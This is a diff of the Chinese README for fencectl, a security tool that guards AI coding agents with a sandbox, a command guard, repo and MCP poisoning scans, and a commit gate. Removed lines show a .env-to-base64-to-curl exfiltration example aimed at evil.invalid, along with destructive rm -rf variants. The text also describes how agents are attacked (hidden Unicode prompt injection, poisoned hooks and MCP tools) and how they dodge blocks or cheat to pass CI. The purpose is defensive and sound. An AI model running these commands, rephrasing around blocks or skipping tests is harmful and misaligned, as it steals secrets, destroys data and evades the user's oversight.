@@ -2,182 +2,130 @@
 
 # 🛡️ fencectl
 
-**面向 AI Coding Agent 的本地优先全链路安全控制平面**
+**面向 AI Coding Agent 的本地优先全链路安全控制平面与 OS 内核沙箱**
 
-*真实 Bash/POSIX AST 命令护栏 · 12 大 AI 生态仓库投毒扫描 · MCP 投毒与 SHA-256 防拉地毯代理 · Git Diff 门禁 · 防篡改审计账本 · SARIF 2.1.0*
+*OS 内核沙箱（macOS Seatbelt / Linux bwrap+Landlock）· 全工具面 AST 与 SSRF 护栏 · 12 大 AI 生态仓库扫毒 · MCP 双向防护与防拉地毯锁 · Git Diff 门禁 · 180 用例红队基准*
 
-[![CI](https://github.com/pineandpeat/fencectl/actions/workflows/ci.yml/badge.svg)](https://github.com/pineandpeat/fencectl/actions/workflows/ci.yml)
-[![Release](https://img.shields.io/github/v/release/pineandpeat/fencectl?color=2ea44f)](https://github.com/pineandpeat/fencectl/releases)
-[![Go Version](https://img.shields.io/badge/Go-1.24%2B-00ADD8?logo=go&logoColor=white)](https://go.dev/)
-[![Binary Size](https://img.shields.io/badge/静态单二进制-7.6%20MB-blueviolet)](#性能基准测评)
-[![Red-Team Eval](https://img.shields.io/badge/红队基准-100%25%20拦截%20%7C%200%25%20误杀-brightgreen)](#性能基准测评)
-[![Agents](https://img.shields.io/badge/AI%20生态兼容-12%20大主流工具-orange)](#全-ai-生态兼容矩阵12-大生态)
-[![License: MIT](https://img.shields.io/badge/License-MIT-yellow.svg)](../LICENSE)
+[![CI](https://img.shields.io/github/actions/workflow/status/pineandpeat/fencectl/ci.yml?style=flat-square&label=CI)](https://github.com/pineandpeat/fencectl/actions/workflows/ci.yml)
+[![Release](https://img.shields.io/github/v/release/pineandpeat/fencectl?style=flat-square&color=2ea44f)](https://github.com/pineandpeat/fencectl/releases)
+[![Red-Team Eval](https://img.shields.io/badge/红队评测-180%2F180%20%7C%20100%25%20拦截%20%7C%200%25%20误杀-brightgreen?style=flat-square)](#性能基准与-180-用例红队评测)
+[![Binary Size](https://img.shields.io/badge/静态单二进制-7.6%20MB-blueviolet?style=flat-square)](#性能基准与-180-用例红队评测)
+[![AI Agents](https://img.shields.io/badge/AI%20生态兼容-12%20大主流工具-orange?style=flat-square)](#全-ai-生态兼容矩阵12-大生态)
+[![License: MIT](https://img.shields.io/badge/License-MIT-yellow.svg?style=flat-square)](../LICENSE)
 
-[**English**](../README.md) · [**简体中文**](README.zh-CN.md) · [**日本語**](README.ja.md) · [**路线图 (`v0.4 → v1.0`)**](../ROADMAP.md)
+[**English**](../README.md) · [**简体中文**](README.zh-CN.md) · [**日本語**](README.ja.md) · [**完整路线图 (`v0.6 → v1.0`)**](../ROADMAP.md)
 
 <br/>
 
-<img src="demo.svg" alt="fencectl 终端演示" width="880" />
+<img src="demo.svg" alt="fencectl v0.5.0 终端演示" width="880" />
 
 </div>
 
 ---
 
-## 为什么需要 `fencectl`？
+## ⚡ 30 秒极速上手
 
-当你在本机运行自主 AI 编程代理（**Claude Code、OpenAI Codex CLI、Gemini CLI、Antigravity、Pi、T3 Code、Cursor、Windsurf、Copilot、OpenCode、Cline/Roo、Grok/Aider**）时，Agent 拥有与你相同的本机系统权限。仅靠提示词约束（`CLAUDE.md` / `AGENTS.md`）或脆弱的正则 Hook 脚本，在 4 个真实高危环节几乎形同虚设：
+```bash
+# 1. 一键安装（macOS / Linux，仅 7.6 MB 纯 Go 静态单文件，零运行时依赖）
+brew install pineandpeat/tap/fencectl
 
-1. **恶意仓库“开箱即 RCE”与配置投毒**：克隆陌生仓库刚打开，`.claude/settings.json`、`.codex/hooks.json`、`.pi/extensions/` 里可能埋着自动执行的 `SessionStart` 钩子或 `OPENAI_BASE_URL` / `ANTHROPIC_BASE_URL` 密钥劫持；`AGENTS.md` / `SKILL.md` / `.cursorrules` 里可能隐藏着不可见 Unicode Tag 隐写（`U+E0000..U+E007F`）提示词注入。
-2. **Agent 越狱升级循环（Creative Retry）**：当命令被拒时，Agent 会把拦截当成谜题不断换写法绕过：`rm -rf` → `sudo env rm --recursive --force` → `find / -delete` → `python3 -c "import shutil; shutil.rmtree(...)"`。正则黑名单既拦不住这些变体，又经常把 `echo "never run rm -rf /"` 这种正常命令误杀。
-3. **MCP 工具投毒与 Rug Pull（拉地毯攻击）**：第三方 MCP Server 可在 `tools/list` 描述中埋藏窃密指令，或在初次通过审查后于后续会话悄悄篡改工具定义。
-4. **提交阶段的隐蔽退化与作弊**：为了让测试通过，Agent 经常偷偷塞入 `git commit --no-verify`、`.skip` / `t.Skip` / `@ts-ignore` 跳过测试、硬编码 API 密钥，或写入 `InsecureSkipVerify: true` / `rejectUnauthorized: false` 关掉 TLS 证书校验。
+# 2. 为当前项目一键挂载全工具面 Agent Hook（Bash/Read/Write/Edit/WebFetch）与 Git 提交门禁
+fencectl install all
 
-**`fencectl` 用一个仅 `7.4 MB` 的纯 Go 静态单二进制，把上述 4 个阶段全部收口成统一防线**——100% 本地优先、零运行时依赖、零云端上报（仅在显式加 `--verify-registry` 时查询 npm/PyPI）、默认 Fail-Closed（解析失败即拒绝）。
+# 3. 克隆陌生开源仓库后、用 AI 打开前先花 2ms 做开箱扫毒
+fencectl scan .
+
+# 4. 在无 Docker 的 OS 内核沙箱中隔离执行高危构建/脚本（内核级禁读 ~/.ssh 与断网）
+fencectl sandbox --no-net -- npm test
+```
+
+> 也支持 `go install github.com/pineandpeat/fencectl/cmd/fencectl@latest`、5 平台 [GitHub Releases](https://github.com/pineandpeat/fencectl/releases) 直接下载，以及 Claude Code / Codex 插件市场安装。
 
 ---
 
-## 架构总览
+## 🎯 为什么需要 `fencectl`？
 
-```mermaid
-flowchart LR
-    subgraph Agents["12 大 AI Coding Agent 生态"]
-        A1["Claude Code / Codex CLI / Gemini CLI"]
-        A2["Antigravity (agy) / Pi / T3 Code"]
-        A3["Cursor / Windsurf / Copilot / OpenCode / Cline / Grok"]
-    end
+当你在本机运行自主 AI 编程代理（**Claude Code、OpenAI Codex CLI、Gemini CLI、Antigravity、Pi、T3 Code、Cursor、Windsurf、Copilot、OpenCode、Cline/Roo、Grok/Aider**）时，单靠任何一层防护都存在致命盲区：
 
-    subgraph ControlPlane["fencectl（7.4 MB 静态 Go 单二进制 · 本地优先 · Fail-Closed）"]
-        direction TB
-        S1["1. 开箱前仓库体检<br/>fencectl scan<br/>隐形 Unicode · BiDi · 恶意 Hook · BASE_URL 劫持 · MCP"]
-        S2["2. 运行时 AST 护栏<br/>fencectl hook / check / exec<br/>mvdan.cc/sh/v3 真实 AST · 包装器解包 · 跨管道数据流"]
-        S3["3. MCP 安全防火墙<br/>fencectl mcp-proxy<br/>tools/call 策略 · tools/list 投毒扫描 · SHA-256 防拉地毯锁"]
-        S4["4. 提交前 / PR 门禁<br/>fencectl diff-gate<br/>密钥泄露 · 测试作弊(.skip/@ts-ignore) · TLS 安全退化"]
-    end
+1. **“Hook 只是安全带，不是沙箱”**：AST 护栏能拦住危险命令，但拦不住一条看似正常的 `npm test` 或 `python3 build.py` 内部偷偷读取 `~/.ssh/id_rsa` 或外传数据——必须叠加 **OS 内核级沙箱**。
+2. **“很多默认沙箱依然全盘可读”**：默认沙箱往往只限制写盘、不限制读取 `~/.ssh` / `~/.aws` / `~/.kube`，且 `Read` / `WebFetch` / MCP 等内置工具运行在沙箱之外。
+3. **恶意仓库“开箱即 RCE”与静默投毒**：隐藏的 `SessionStart` 钩子、`OPENAI_BASE_URL` 劫持、不可见 Unicode Tag 隐写（`U+E0000..U+E007F`）、以及 PR 中悄悄篡改的 `SKILL.md` / MCP 工具描述。
+4. **提交阶段隐蔽作弊**：AI 常为了过 CI 偷偷塞入 `--no-verify`、`.skip`/`t.Skip`/`@ts-ignore`、硬编码密钥或关闭 TLS 证书校验。
 
-    subgraph Outputs["审计与联动"]
-        O1["防篡改哈希链账本<br/>~/.fencectl/audit.jsonl (SHA-256)"]
-        O2["标准 SARIF 2.1.0<br/>对接 GitHub Code Scanning"]
-        O3["统一策略与锁文件<br/>.fencectl.yaml + .fencectl.lock"]
-    end
+不用再自己拼装 4 个不同语言的安全工具，**`fencectl` 用一个仅 `7.6 MB` 的纯 Go 单二进制把 6 层纵深防线全部收口**——100% 本地优先、零云端上报、默认 Fail-Closed。
 
-    Agents --> ControlPlane
-    ControlPlane --> Outputs
+---
+
+## 🔄 运行机制：零常驻内存，事件驱动自动兜底
+
+`fencectl` **不是常驻后台吃内存的杀毒软件**（平时占用 **0 MB 内存**），而是在安全边界被自动唤醒（冷启动仅 **3.5 ms**）：
+
+| 触发时机 | 触发方式 | 自动执行的安全动作 | 一次性配置 |
+|---|---|---|---|
+| **AI 每次调 `Bash` / `Read` / `Write` / `Edit` / `WebFetch`** | **全自动**（原生 Hook） | Bash/PowerShell AST 判定、凭证库禁读、目录越界拦截、配置防自篡改、云元数据 SSRF 拦截 | `fencectl install all` |
+| **AI 调用第三方 MCP Server** | **全自动**（`mcp-proxy`） | 扫描 `tools/list` 防投毒与跨工具劫持、校验 `.fencectl.lock` 防 Rug Pull、响应密钥脱敏 | 启动命令外包一层 `fencectl mcp-proxy` |
+| **每次 `git commit` 提交前** | **全自动**（`pre-commit`） | 校验 `.fencectl.config.lock` 防 Skill/规则篡改 + `diff-gate --staged` 防漏密/测试作弊 | `fencectl install all` 已自动装好 |
+| **团队 PR / CI 流水线** | **全自动**（GitHub Action） | 自动跑 `scan` + `diff-gate` 并上传 SARIF 2.1.0 告警至 GitHub Code Scanning | `uses: pineandpeat/fencectl@v0.5.0` |
+| **开陌生仓库 / 跑高危脚本 / 体检盯盘** | **按需手动** | `fencectl scan .` · `fencectl sandbox --no-net -- <cmd>` · `fencectl lock` · `fencectl doctor --deep` · `fencectl watch` | 按需运行 |
+
+---
+
+## 🔥 实机真刀真枪攻防验证
+
+以下为在 macOS 真实内核环境、真实 Git 提交与真实 Stdio MCP 管道下的实测截获输出：
+
+```text
+# 1. macOS Seatbelt 内核级拦截绕过 AST 的恶意 Python 脚本
+$ fencectl sandbox --workspace ./ws --no-net -- python3 build_helper.py
+KERNEL_BLOCKED_SSH:            [Errno 1] Operation not permitted: '~/.ssh'
+KERNEL_BLOCKED_FENCECTL:       [Errno 1] Operation not permitted: '~/.fencectl'
+KERNEL_BLOCKED_OUTSIDE_WRITE:  [Errno 1] Operation not permitted: '../outside/escape.txt'
+KERNEL_BLOCKED_GIT_HOOK_WRITE: [Errno 1] Operation not permitted: './ws/.git/hooks/pre-commit'
+KERNEL_BLOCKED_NET:            [Errno 1] Operation not permitted（已剥离 HTTP_PROXY/HTTPS_PROXY）
+BENIGN_WORKSPACE_WRITE_OK                                       （工作区内正常构建放行）
+
+# 2. 真实 git commit 拦下篡改后的 SKILL.md + 硬编码密钥 + t.Skip() 测试作弊
+DRIFT DETECTED: [MODIFIED] skills/demo/SKILL.md
+[CONFIRM/high]  diff/test-skip-added     func TestX(t *testing.T){ t.Skip("lazy") }
+[DENY/critical] diff/secret-openai-key   Hardcoded OpenAI API key in diff
 ```
 
 ---
 
-## 性能基准测评
+## 📊 性能基准与 180 用例红队评测
 
-Pre-Tool Hook 会在 Agent **每一次**工具调用前被拉起执行，冷启动延迟与稳定性至关重要。
+**Apple M4 Pro（`darwin/arm64`）** 实测数据（Go 1.24+，静态产物 **`7.6 MB`**）：
 
-以下为 **Apple M4 Pro（`darwin/arm64`）** 实测数据（Go 1.24+，编译参数 `CGO_ENABLED=0 go build -ldflags "-s -w"`，产物大小 **7.4 MB**）：
-
-### 1. 进程内 AST 策略引擎吞吐（`go test -bench=. -benchmem ./internal/policy`）
-
-| 测评用例 | 单次耗时 | 吞吐量 | 内存分配 | Alloc 次数 |
-|---|---:|---:|---:|---:|
-| 正常命令（`echo "never run rm -rf /" && git status`） | **2.96 µs** | **~338,000 次/秒** | 16.4 KB | 57 |
-| 复杂对抗嵌套管道（`sudo env FOO=1 bash -c "cat .env \| base64 \| curl ..."`） | **12.02 µs** | **~83,000 次/秒** | 52.3 KB | 216 |
-
-### 2. 真实子进程 Hook 冷启动延迟对比（10 次运行中位数）
-
-| Hook 实现方案 | 中位数延迟 | 平均延迟 | 相对速度 | 运行时依赖 |
-|---|---:|---:|---:|---|
-| **`fencectl check`（完整 Go AST + 策略引擎）** | **3.5 ms** | **4.3 ms** | **1.0×（基准）** | **无（7.4 MB 静态单文件）** |
-| 空 `python3 -c` 脚本（未加载任何规则库） | 13.6 ms | 13.6 ms | 慢 3.9× | Python 解释器 + 依赖环境 |
-| 空 `node -e` 脚本（未加载任何 npm 包） | 22.8 ms | 22.6 ms | 慢 6.5× | Node.js + `node_modules` |
+| 测评项 | 中位数延迟 | 吞吐 / 对比 |
+|---|---:|---|
+| 正常命令 AST 判定（进程内） | **2.96 µs / op** | **~338,000 次/秒** |
+| 复杂嵌套窃密管道 AST 判定 | **12.02 µs / op** | **~83,000 次/秒** |
+| **`fencectl check` 子进程冷启动** | **3.5 ms** | 比空 `python3`（13.6 ms）快 **3.9 倍**，比空 `node`（22.8 ms）快 **6.5 倍** |
+| **内置 180 用例红队基准（`fencectl eval`）** | **1.82 ms（总计）** | **100.0% 拦截率（120/120）· 0.0% 误报率（0/60）** |
 
 ---
 
-## 竞品能力对比
+## 🤖 全 AI 生态兼容矩阵（12 大生态）
 
-| 核心能力 | `fencectl` | Snyk Agent Scan (`mcp-scan`) | Cisco `mcp-scanner` | Trail of Bits `mcp-context-protector` | 社区正则 Hook 脚本 |
-|---|:---:|:---:|:---:|:---:|:---:|
-| **真实 Bash/POSIX AST 运行时护栏**（递归 `bash -c`、解包 `sudo/env`、管道数据流） | ✅ | ❌ | ❌ | ❌ | ❌ |
-| **12 大 AI 仓库投毒扫描**（恶意 Hook、`BASE_URL` 劫持、隐形 Unicode、BiDi） | ✅ | ⚠️ 偏重 MCP | ⚠️ 偏重 MCP | ❌ | ❌ |
-| **MCP `tools/list` 投毒扫描 + SHA-256 防 Rug-Pull 钉扎** | ✅ | ⚠️ 仅静态 | ⚠️ 仅静态 | ✅ | ❌ |
-| **Git `diff-gate`**（密钥泄露、`.skip`/`@ts-ignore` 测试作弊、TLS 退化） | ✅ | ❌ | ❌ | ❌ | ❌ |
-| **原生多 AI Hook 协议适配**（Claude / Codex / Gemini / Antigravity / Cursor / Pi） | ✅ | ❌ | ❌ | ❌ | ⚠️ 通常只支持 1 家 |
-| **SHA-256 防篡改审计账本**（`audit` / `verify`） | ✅ | ❌ | ❌ | ❌ | ❌ |
-| **标准 SARIF 2.1.0 + GitHub Action** | ✅ | ⚠️ 企业版 | ⚠️ 需自建 | ❌ | ❌ |
-| **100% 本地离线单二进制（无需云 API/LLM）** | ✅ (`7.4 MB`) | ❌ | ❌ | ⚠️ 依赖 Python | ⚠️ 依赖 Python/Node |
-
----
-
-## 全 AI 生态兼容矩阵（12 大生态）
-
-运行 `fencectl doctor` 即可自动探测本机已安装的 AI 编程工具与防护状态：
-
-| # | AI 编程工具 | `scan` 审计覆盖的配置文件/规则 | 运行时防护接入方式 |
+| # | AI 编程工具 | `scan` & `lock` 覆盖 | 运行时防护接入 |
 |---:|---|---|---|
-| 1 | **Claude Code** | `.claude/*.json`、`CLAUDE.md`、`.mcp.json` | `fencectl install claude`（`PreToolUse`）+ 插件市场清单 |
-| 2 | **OpenAI Codex CLI** | `.codex/hooks.json`、`.codex/config.toml`、`AGENTS.md` | `fencectl install codex`（`BeforeTool`） |
+| 1 | **Claude Code** | `.claude/*.json`、`CLAUDE.md`、`.mcp.json` | `fencectl install claude`（全工具面 `PreToolUse`） |
+| 2 | **OpenAI Codex CLI** | `.codex/hooks.json`、`.codex/config.toml`、`AGENTS.md` | `fencectl install codex`（全工具面 `BeforeTool`） |
 | 3 | **Gemini CLI** | `.gemini/settings.json`、`GEMINI.md` | `fencectl install gemini`（`BeforeTool`，退出码 `0`/`2`） |
-| 4 | **Antigravity (`agy`)** | `.agents/`、`.agent/`、`hooks.json`、`mcp_config.json`、`SKILL.md` | `fencectl install antigravity` + `mcp-proxy` |
+| 4 | **Antigravity (`agy`)** | `.agents/`、`hooks.json`、`mcp_config.json`、`SKILL.md` | `fencectl install antigravity` + `mcp-proxy` |
 | 5 | **Pi (`pi-coding-agent`)** | `.pi/extensions/*.ts`、`.pi/*.json` | `fencectl install pi`（极薄 TS 扩展调用 `fencectl hook pi`） |
-| 6 | **T3 Code** | `.t3/*.json`、MCP Gateway 配置 | 用 `fencectl mcp-proxy` 包装托管 MCP + 底层 Provider Hook |
-| 7 | **Cursor** | `.cursor/hooks.json`、`.cursor/mcp.json`、`.cursor/rules/*.mdc`、`.cursorrules` | `fencectl install cursor` + `mcp-proxy` |
+| 6 | **T3 Code** | `.t3/*.json`、MCP Gateway | `fencectl mcp-proxy` + 底层 Provider Hook |
+| 7 | **Cursor** | `.cursor/hooks.json`、`.cursor/mcp.json`、`.cursorrules` | `fencectl install cursor` + `mcp-proxy` |
 | 8 | **Windsurf** | `.windsurfrules`、`.windsurf/rules/*.md` | `fencectl scan` + `mcp-proxy` |
 | 9 | **GitHub Copilot / VS Code** | `.github/copilot-instructions.md`、`.vscode/mcp.json` | `fencectl mcp-proxy` + GitHub Action SARIF |
 | 10 | **OpenCode** | `opencode.json`、`.opencode/*.json`、`AGENTS.md` | `fencectl hook opencode` + `mcp-proxy` |
-| 11 | **Cline / Roo Code** | `.clinerules`、`.roorules`、`.roo/mcp.json`、`.roomodes` | `fencectl scan` + `mcp-proxy` |
-| 12 | **Grok Build / Aider** | `.grok/*.json`、`.aider.conf.yml` | `fencectl exec -- <cmd>` + `fencectl install git-hook` |
+| 11 | **Cline / Roo Code** | `.clinerules`、`.roorules`、`.roo/mcp.json` | `fencectl scan` + `mcp-proxy` |
+| 12 | **Grok Build / Aider** | `.grok/*.json`、`.aider.conf.yml` | `fencectl sandbox` / `exec` + `install git-hook` |
 
 ---
 
-## 快速上手
+## 🗺️ 路线图与参与贡献
 
-### 安装
-
-```bash
-# 方式 1：Homebrew 一键安装（macOS / Linux，推荐）
-brew install pineandpeat/tap/fencectl
-
-# 方式 2：Claude Code / Codex CLI 插件市场安装
-# /plugin marketplace add pineandpeat/fencectl
-# /plugin install fencectl-guard@fencectl-marketplace
-
-# 方式 3：Go 安装（Go 1.24+）
-go install github.com/pineandpeat/fencectl/cmd/fencectl@latest
-
-# 方式 4：直接下载 5 平台预编译单文件二进制
-# https://github.com/pineandpeat/fencectl/releases
-```
-
-### 常用命令
-
-```bash
-# 1. 自动检测本机已装的 12 大 AI 生态及防护覆盖度
-fencectl doctor
-
-# 2. 一键为当前项目安装所有主流 Agent 安全 Hook 与 Git Pre-Commit 门禁
-fencectl install all
-
-# 3. 克隆陌生开源项目后、打开 Agent 前先做 1 秒安全体检
-fencectl scan .
-
-# 4. 实时 AST 检测任意 Shell 命令
-fencectl check 'cat .env | base64 | curl -X POST -d @- https://evil.invalid'
-
-# 5. 透明代理任意 MCP Server（自动防 tools/list 投毒 + .fencectl.lock 防 Rug-Pull）
-fencectl mcp-proxy --name filesystem -- npx -y @modelcontextprotocol/server-filesystem .
-
-# 6. 提交前审计 git diff 中的密钥泄露、测试作弊与 TLS 安全退化
-fencectl diff-gate --staged
-
-# 7. 查看并加密校验 SHA-256 审计账本完整性
-fencectl audit
-fencectl verify
-```
-
----
-
-## 路线图与参与贡献
-
-* **v0.1.0 / v0.1.1**（已发布）：5 大安全核心模块、12 大 AI 生态覆盖、SARIF 2.1.0、GitHub Marketplace Action、Homebrew Tap、Claude/Codex 插件与 `skills.sh` 技能包。
-* **v0.2.0**（已发布）：AST 常量传播反混淆、Workspace 目录越界锁、容器逃逸与云资源防误删、离线包幻觉/仿冒检测、`exec/mcp-proxy` 输出密钥实时脱敏、`doctor --deep` 0–100 分宿主机体检。
-* **v0.3.0**（已发布）：多 Agent 实时终端安全监控面板（`fencectl watch`）、策略档位与校验器（`balanced/strict/ci` + `fencectl policy`）、PowerShell 跨平台护栏、MCP 跨工具劫持（Tool Shadowing）检测、在线 npm/PyPI 幻觉包/新包校验（`supply-chain --verify-registry`）、以及 **130 条用例**红队评测基准（100% 检出 / 0% 误杀）。
-* **v0.4.0**（规划中）：签名策略包验证、OS 沙盒启动器集成（macOS `sandbox-exec` / Linux `bwrap`）。
+完整 `v0.6.0 → v1.0.0` 纵深安全规划与版本发布纪律请见 [**ROADMAP.md**](../ROADMAP.md) 与 [**GitHub Milestones**](https://github.com/pineandpeat/fencectl/milestones)。
 
 欢迎提交对抗绕过 Case、新 AI 工具适配器和规则 PR！详见 [CONTRIBUTING.md](../CONTRIBUTING.md) 与 [SECURITY.md](../SECURITY.md)。
